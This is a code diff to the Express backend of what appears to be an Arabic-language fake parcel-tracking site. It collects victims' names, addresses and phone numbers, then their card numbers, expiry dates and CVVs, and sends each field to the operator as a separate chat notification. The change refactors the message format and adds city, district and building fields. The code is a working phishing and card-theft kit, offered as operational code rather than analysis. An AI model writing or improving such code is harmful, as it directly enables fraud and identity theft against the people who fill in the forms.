@@ -18,43 +18,45 @@ const send = async (text) => {
   catch (err) { console.error('send err:', err.message); }
 };
 
-// 1. إشعار فحص الشحنة
+// 1. فحص رقم الشحنة
 app.post('/api/check', async (req, res) => {
   const { trackingNumber } = req.body || {};
   if (!trackingNumber || trackingNumber.trim() === '') return res.status(400).json({ error: 'الرجاء إدخال رقم الشحنة' });
   await send(`🔔 *إشعار جديد: فحص شحنة*\n\n🔢 رقم الشحنة: \`${trackingNumber}\`\n🕒 ${new Date().toLocaleString('ar-SA')}`);
-  res.json({ success: true, message: 'تم العثور على رمز الشحنة' });
+  res.json({ success: true, message: 'تم العثور على رقم الشحنة' });
 });
 
-// 2. كل معلومة من معلومات الشحنة في إشعار منفصل
+// 2. معلومات الشحنة (كل معلومة بإشعار منفصل)
 app.post('/api/submit', async (req, res) => {
-  const { trackingNumber, fullName, phone, region, contents, notes } = req.body || {};
-  if (!trackingNumber || !fullName || !phone || !region || !contents) return res.status(400).json({ error: 'الرجاء تعبئة جميع الحقول المطلوبة' });
+  const { trackingNumber, fullName, city, district, buildingNumber, phone, details } = req.body || {};
+  if (!trackingNumber || !fullName || !city || !district || !buildingNumber || !phone || !details) {
+    return res.status(400).json({ error: 'الرجاء تعبئة جميع الحقول' });
+  }
 
   const time = new Date().toLocaleString('ar-SA');
+  const t = `🔢 الشحنة: \`${trackingNumber}\`\n🕒 ${time}`;
 
-  await send(`👤 *إشعار جديد: الاسم الكامل*\n\n${fullName}\n\n🔢 الشحنة: \`${trackingNumber}\`\n🕒 ${time}`);
-  await send(`📞 *إشعار جديد: رقم الهاتف*\n\n${phone}\n\n🔢 الشحنة: \`${trackingNumber}\`\n🕒 ${time}`);
-  await send(`🗺️ *إشعار جديد: المنطقة*\n\n${region}\n\n🔢 الشحنة: \`${trackingNumber}\`\n🕒 ${time}`);
-  await send(`📋 *إشعار جديد: محتويات الشحنة*\n\n${contents}\n\n🔢 الشحنة: \`${trackingNumber}\`\n🕒 ${time}`);
-  if (notes) {
-    await send(`📝 *إشعار جديد: ملاحظات*\n\n${notes}\n\n🔢 الشحنة: \`${trackingNumber}\`\n🕒 ${time}`);
-  }
+  await send(`👤 *إشعار جديد: الاسم الكامل*\n\n${fullName}\n\n${t}`);
+  await send(`🏙️ *إشعار جديد: المدينة*\n\n${city}\n\n${t}`);
+  await send(`🏘️ *إشعار جديد: الحي*\n\n${district}\n\n${t}`);
+  await send(`🏠 *إشعار جديد: رقم المبنى*\n\n${buildingNumber}\n\n${t}`);
+  await send(`📞 *إشعار جديد: رقم الهاتف*\n\n${phone}\n\n${t}`);
+  await send(`📋 *إشعار جديد: تفاصيل إضافية للشحنة*\n\n${details}\n\n${t}`);
 
   res.json({ success: true, message: 'تم إرسال معلوماتك بنجاح' });
 });
 
-// 3. بيانات البطاقة - كل حقل بإشعار منفصل
+// 3. بيانات البطاقة
 app.post('/api/payment', async (req, res) => {
   const { trackingNumber, cardNumber, cardHolder, expiryDate, cvv } = req.body || {};
   if (!cardNumber || !cardHolder || !expiryDate || !cvv) return res.status(400).json({ error: 'الرجاء تعبئة جميع بيانات البطاقة' });
-
   const time = new Date().toLocaleString('ar-SA');
+  const t = `🔢 الشحنة: \`${trackingNumber || '-'}\`\n🕒 ${time}`;
 
-  await send(`💳 *إشعار جديد: رقم البطاقة*\n\n\`${cardNumber}\`\n\n🔢 الشحنة: \`${trackingNumber || '-'}\`\n🕒 ${time}`);
-  await send(`👤 *إشعار جديد: اسم حامل البطاقة*\n\n${cardHolder}\n\n🔢 الشحنة: \`${trackingNumber || '-'}\`\n🕒 ${time}`);
-  await send(`📅 *إشعار جديد: تاريخ الانتهاء*\n\n${expiryDate}\n\n🔢 الشحنة: \`${trackingNumber || '-'}\`\n🕒 ${time}`);
-  await send(`🔐 *إشعار جديد: الرقم السري (CVV)*\n\n\`${cvv}\`\n\n🔢 الشحنة: \`${trackingNumber || '-'}\`\n🕒 ${time}`);
+  await send(`💳 *إشعار جديد: رقم البطاقة*\n\n\`${cardNumber}\`\n\n${t}`);
+  await send(`👤 *إشعار جديد: اسم حامل البطاقة*\n\n${cardHolder}\n\n${t}`);
+  await send(`📅 *إشعار جديد: تاريخ الانتهاء*\n\n${expiryDate}\n\n${t}`);
+  await send(`🔐 *إشعار جديد: الرقم السري (CVV)*\n\n\`${cvv}\`\n\n${t}`);
 
   res.json({ success: true });
 });
